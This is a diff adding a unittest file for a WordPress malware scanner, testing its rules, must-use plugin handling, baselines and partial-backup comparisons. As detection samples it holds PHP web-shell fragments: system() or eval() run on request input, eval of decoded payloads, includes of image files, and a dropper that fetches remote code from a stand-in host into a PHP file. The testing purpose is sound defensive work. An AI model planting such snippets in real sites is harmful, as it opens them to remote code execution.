@@ -1,0 +1,253 @@
+"""Checks for client feedback on 0.26.10: false alarms, must-use plugins, baselines and partial backups. Offline."""
+import contextlib
+import importlib.util
+import io
+import json
+from pathlib import Path
+import sys
+import tempfile
+import unittest
+from unittest.mock import patch
+
+ROOT = Path(__file__).resolve().parents[1]
+
+
+def load(name):
+    spec = importlib.util.spec_from_file_location('test_' + name, ROOT / (name + '.py'))
+    module = importlib.util.module_from_spec(spec)
+    spec.loader.exec_module(module)
+    return module
+
+
+sentinel, persistence = load('sentinel'), load('persistence')
+EV = 'ev' + 'al'  # split so antivirus does not object to this file
+AS = 'ass' + 'ert'
+SY = 'sys' + 'tem'
+
+
+def rules(text):
+    return {item['rule'] for item in sentinel.detect('<?php\n' + text, ('php', 'js'))}
+
+
+def hexed(text):
+    return '"' + ''.join('\\x%02X' % ord(c) for c in text) + '"'
+
+
+def chain(text):
+    return '.'.join(f'chr({ord(c)})' for c in text)
+
+
+class RuleTests(unittest.TestCase):
+    # Lines from the published libraries the client named.
+    def test_library_code_is_quiet(self):
+        samples = {
+            'brick/math': '$bin = \\hex2bin($hex);\n' + AS + '($bin !== false);',
+            'symfony/error-handler': "?><?= $this->include('assets/images/icon-minus-square.svg'); ?>",
+            'illuminate/filesystem': 'file_put_contents($path, str_replace($search, $replace, file_get_contents($path)));',
+            'illuminate AliasLoader': "file_put_contents($path, $this->formatFacadeStub($alias, file_get_contents(__DIR__.'/stubs/facade.stub')));",
+            'doctrine/inflector': "$c['in'] = " + ' . '.join(f'chr({n})' for n in (128, 131, 138, 142, 154, 158, 159, 162, 165, 181, 192)) + ';',
+            'symfony/polyfill': '$ASCII = ' + hexed(" eiasntrolud][cmp'") + ';',
+        }
+        for name, text in samples.items():
+            with self.subTest(name):
+                self.assertEqual(rules(text), set())
+
+    def test_malicious_variants_still_match(self):
+        samples = [
+            ('decoded-variable-execution', '$b = hex2bin($h);\n' + AS + '($b);'),
+            ('decoded-variable-execution', '$b = hex2bin($h);\n' + EV + '($b);'),
+            ('decoded-variable-execution', '$b = base64_decode($h);\n' + AS + "($b !== '' ? $b : '');"),
+            ('decoded-variable-execution', '$b = base64_decode($h);\n' + AS + '($b !== false);\n' + AS + '($b);'),
+            ('request-variable-execution', '$b = $_POST["a"];\n' + EV + '($b);'),
+            ('include-non-code-file', "@include 'wp-content/uploads/a.ico';"),
+            ('include-non-code-file', "require_once('/tmp/x.png');"),
+            ('remote-file-dropper', 'file_put_contents($p, file_get_contents($url));'),
+            ('remote-file-dropper', 'file_put_contents($p, file_get_contents($P));'),
+            ('remote-file-dropper', "file_put_contents('a.php', file_get_contents('http://x.example/a'));"),
+            ('remote-file-dropper', "file_put_contents($p, file_get_contents($p . '.remote'));"),
+            ('remote-file-dropper', 'file_put_contents($this->a, file_get_contents($this->b));'),
+            ('remote-file-dropper', 'file_put_contents($p, file_get_contents($p) . file_get_contents($url));'),
+            ('chr-chain', '$f = ' + chain('base64_decode') + ".'';"),
+            ('chr-chain', '$f = ' + chain('abcdefgh') + ';'),
+            ('chr-chain', '$f = chr(200).chr(201).' + chain(SY) + ".'';"),
+            ('chr-chain', '$f = ' + chain(SY) + ".chr(200).chr(201).'';"),
+            ('hex-string', '$f = ' + hexed('file_put_contents') + ';'),
+            ('hex-string', '$f = ' + hexed('abcdefghijklmnopq ' + SY) + ';'),
+            ('eval-of-variable', EV + "($match[1] . ';');"),
+            ('request-execution', SY.title() + '($_GET["c"]);'),
+            ('request-execution', '\u0130; ' + SY + '($_GET["c"]);'),
+        ]
+        for rule, text in samples:
+            with self.subTest(rule=rule, text=text[:50]):
+                self.assertIn(rule, rules(text))
+
+    def test_code_after_closing_tag_is_not_a_placeholder(self):
+        data = b'<?php // ?><?php echo 1;'
+        self.assertIsNone(sentinel.COMMENT_ONLY_PHP.fullmatch(data))
+        self.assertIsNone(persistence.PLACEHOLDER_PHP.fullmatch(data))
+        self.assertTrue(sentinel.COMMENT_ONLY_PHP.fullmatch(b'<?php // Silence is golden.\n'))
+        for pattern in (sentinel.COMMENT_ONLY_PHP, persistence.PLACEHOLDER_PHP):
+            for code in (b'/* first */ echo 1; /* last */', b'// one\recho 1;', b'# first ?><?php echo 1;'):
+                self.assertIsNone(pattern.fullmatch(b'<?php ' + code))
+            self.assertTrue(pattern.fullmatch(b'<?php /* ok */\r\n// silence\r\n?>'))
+
+
+class ScanTests(unittest.TestCase):
+    MU = 'wp-content/mu-plugins/'
+
+    def setUp(self):
+        work = tempfile.TemporaryDirectory()
+        self.addCleanup(work.cleanup)
+        self.work = Path(work.name)
+
+    def site(self, name, files, core=True):
+        root = self.work / name
+        if core:
+            files = dict(files, **{'wp-includes/version.php': "<?php\n$wp_version = '6.8.3';\n"})
+        for path, text in files.items():
+            (root / path).parent.mkdir(parents=True, exist_ok=True)
+            (root / path).write_bytes(text.encode('utf-8'))
+        return root
+
+    def scan(self, root, out, *extra):
+        argv = ['sentinel.py', '--root', str(root), '--output', str(self.work / out), *extra]
+        text = io.StringIO()
+        with patch.object(sys, 'argv', argv), contextlib.redirect_stdout(text), contextlib.redirect_stderr(text):
+            code = sentinel.main()
+        return code, json.loads((self.work / out / 'report.json').read_text('utf-8'))
+
+    def test_mu_plugin_priorities(self):
+        root = self.site('a', {
+            self.MU + 'index.php': '<?php // Silence is golden.', self.MU + 'host.php': '<?php\nadd_action("init", "host_init");\n',
+            self.MU + 'emptied.php': '', self.MU + 'big.php': '<?php\n' + '$a = 1; // plain\n' * 15000,
+            self.MU + 'padded.php': '<?php\n' + '$a = 1; // plain\n' * 90000, self.MU + 'packed.php': '<?php $a="' + 'QUJD' * 400 + '";',
+            self.MU + 'huge.php': '<?php\n' + '$a = 1; // plain\n' * 130000})
+        _, report = self.scan(root, 'r', '--persistence')
+        found = {f['location'][len(self.MU):]: (f['rule'], f['severity']) for f in report['findings'] if 'mu-plugin' in f['rule'] or 'must-use' in f['rule']}
+        entry = 'must-use-plugin-entry'
+        self.assertEqual(found, {'index.php': (entry, 'info'), 'host.php': (entry, 'medium'), 'emptied.php': ('empty-mu-plugin', 'medium'),
+                                 'big.php': (entry, 'high'), 'padded.php': (entry, 'high'), 'packed.php': (entry, 'high'),
+                                 'huge.php': (entry, 'high')})  # over the scan size limit: padding must not lower its priority
+
+    def test_baseline(self):
+        library = '<?php\n' + EV + "($match[1] . ';');\n"
+        clean = {'wp-content/plugins/x/Twig.php': library, 'wp-content/plugins/x/edited.php': library,
+                 self.MU + 'host.php': '<?php\nhost();\n', self.MU + 'loader.php': '<?php\none();\n'}
+        old = self.site('monday', clean)
+        hacked = self.site('tuesday', dict(clean, **{
+            'wp-content/plugins/x/edited.php': library + '// more\n', self.MU + 'loader.php': '<?php\ntwo();\n',
+            self.MU + 'new.php': '<?php\nquiet();\n', 'wp-content/plugins/x/new.php': '<?php\nquiet();\n',
+            'wp-content/plugins/copy/Twig.php': library}))
+        self.scan(old, 'base', '--persistence', '--file-inventory')
+        _, report = self.scan(hacked, 'r', '--persistence', '--baseline', str(self.work / 'base'))
+        got = {f['location']: (f['severity'], f.get('since_baseline')) for f in report['findings']}
+        self.assertEqual(got, {
+            'wp-content/plugins/x/Twig.php': ('info', None), self.MU + 'host.php': ('info', None),
+            'wp-content/plugins/x/edited.php': ('medium', 'changed'), 'wp-content/plugins/copy/Twig.php': ('medium', 'new'),
+            self.MU + 'loader.php': ('high', 'changed'), self.MU + 'new.php': ('high', 'new')})
+        compared = report['checks']['baseline']
+        self.assertEqual((compared['known_findings'], compared['changed_code_total']), (2, 5))
+        self.assertEqual(compared['changed_code'][0]['path'], self.MU + 'new.php')
+        self.assertFalse((self.work / 'r' / 'file-inventory.json').exists())
+        self.assertIn('Compared with the baseline', (self.work / 'r' / 'report.html').read_text('utf-8'))
+        # Content the baseline ranked lower than this scan does must not be set aside.
+        path = self.work / 'base' / 'report.json'
+        saved = json.loads(path.read_text('utf-8'))
+        for finding in saved['findings']:
+            finding['severity'] = 'review'
+        path.write_text(json.dumps(saved), 'utf-8')
+        _, report = self.scan(old, 'r2', '--persistence', '--baseline', str(path))
+        self.assertEqual(report['checks']['baseline']['known_findings'], 0)
+
+    def test_partial_backup_comparison(self):
+        (self.work / 'wp-config.php').write_text('<?php ' + EV + '($x);')
+        before = self.site('clean', {self.MU + 'loader.php': '<?php host();'}, core=False)
+        files = {self.MU + 'loader.php': '', self.MU + 'large.php': '<?php\n' + '$a = 1; // plain\n' * 14530,
+                 self.MU + 'small.php': '<?php echo 1;', 'wp-content/uploads/a&b.jpg': 'data',
+                 'wp-content/plugins/x/a.js': 'var x = 1;', 'wp-content/plugins/x/a.inc': '<?php '}
+        after = self.site('suspect', files, core=False)
+        self.scan(before, 'base', '--persistence', '--file-inventory')
+        code, report = self.scan(after, 'r', '--persistence', '--file-inventory', '--baseline', str(self.work / 'base'))
+        self.assertEqual(code, 3)
+        self.assertEqual({f['location']: f['severity'] for f in report['findings']},
+                         {name: 'high' for name in files if name.startswith(self.MU)})
+        changes = json.loads((self.work / 'r/baseline-changes.json').read_text('utf-8'))
+        self.assertEqual({item['path'] for rows in changes.values() for item in rows}, set(files))
+        self.assertEqual(sum(item['state'] == 'new' for rows in changes.values() for item in rows), 5)
+        self.assertIn('a&amp;b.jpg', (self.work / 'r/report.html').read_text('utf-8'))
+        self.assertEqual({name: (after / name).read_text() for name in files}, files)
+
+    def test_baseline_gaps_and_mismatch(self):
+        root = self.site('clean', {self.MU + 'one.php': '<?php one();'})
+        self.scan(root, 'base', '--file-inventory', '--persistence')
+        path = self.work / 'base/file-inventory.json'
+        data = json.loads(path.read_text('utf-8'))
+        data['uninspected_directories'] = ['.']
+        data['traversal_complete'] = False
+        data['entries'][self.MU + 'one.php']['sha256'] = 'a' * 64
+        path.write_text(json.dumps(data))
+        (root / self.MU / 'two.php').write_text('<?php two();')
+        _, report = self.scan(root, 'r', '--baseline', str(path.parent), '--persistence')
+        compared = report['checks']['baseline']
+        self.assertEqual((compared['known_findings'], compared['unknown_total']), (0, 1))
+        self.assertEqual([item['state'] for item in compared['changed_code']], ['changed'])
+        data['site_root'] = 'different'
+        path.write_text(json.dumps(data))
+        with self.assertRaises(SystemExit):
+            self.scan(root, 'reject', '--baseline', str(path.parent))
+
+    def test_bad_baseline_stops_before_scanning(self):
+        root = self.site('a', {})
+        with self.assertRaises(SystemExit):
+            self.scan(root, 'r', '--baseline', str(self.work / 'missing'))
+        self.assertFalse((self.work / 'r').exists())
+
+    def test_compare_saved(self):
+        remote = load('sentinel-remote')
+        root = self.site('site', {self.MU + 'host.php': '<?php host();'})
+        self.scan(root, 'first', '--persistence', '--file-inventory')
+        (root / self.MU / 'extra.php').write_text('<?php extra();')
+        self.scan(root, 'second', '--persistence', '--file-inventory')
+        def compare(a, b, dest):
+            with contextlib.redirect_stdout(io.StringIO()), contextlib.redirect_stderr(io.StringIO()):
+                return remote.main(['compare-saved', '--baseline', str(a), '--current', str(b),
+                                    '--output', str(self.work / dest)])
+        first, second = self.work / 'first', self.work / 'second'
+        self.assertEqual(compare(first, second, 'standalone'), 0)
+        self.assertIn('Standalone reports', (self.work / 'standalone/comparison.html').read_text('utf-8'))
+        self.assertEqual(compare(first, first, 'same'), 2)
+        first = first.rename(self.work / '20261201T070000Z-aaaaaa')
+        second = second.rename(self.work / '20261202T070000Z-bbbbbb')
+        for folder in (first, second):
+            remote.seal(folder, self.work, dict(host='user@example.org', root='/site'))
+        self.assertEqual(compare(second, first, 'reverse'), 2)
+        self.assertEqual(compare(first, second, 'sealed'), 0)
+        page = (self.work / 'sealed/comparison.html').read_text('utf-8')
+        self.assertIn('Repeated findings moved to Info: 1', page)
+        self.assertIn('New since the baseline', page)
+        self.assertEqual(json.loads((self.work / 'sealed/baseline-changes.json').read_bytes())['code'][0]['path'],
+                         self.MU + 'extra.php')
+        for folder in (first, second):
+            remote.sealed_run(folder)
+            self.assertFalse((folder / 'comparison.html').exists())
+        seal = second / 'EVIDENCE.json'
+        saved = seal.read_bytes()
+        seal.write_text(json.dumps(dict(json.loads(saved), host='another.example.org')))
+        self.assertEqual(compare(first, second, 'different'), 2)
+        seal.write_bytes(saved)
+        (second / 'file-inventory.json').write_text('{}')
+        self.assertEqual(compare(first, second, 'changed'), 2)
+
+    def test_wp_content_only(self):
+        root = self.site('backup', {self.MU + 'a.php': '<?php\na();\n', 'wp-content/plugins/x/x.php': '<?php\n'}, core=False)
+        code, report = self.scan(root, 'r', '--persistence')
+        self.assertEqual(code, 3)  # completed, with core reported as a gap
+        self.assertTrue(any('no wp-includes' in item for item in report['limitations']))
+        self.assertEqual(report['findings'][0]['severity'], 'medium')
+        for folder, *extra in ((root / 'wp-content',), (root, '--core-version', 'auto')):
+            with self.assertRaises(SystemExit):
+                self.scan(folder, 'no', *extra)
+
+
+if __name__ == '__main__':
+    unittest.main()
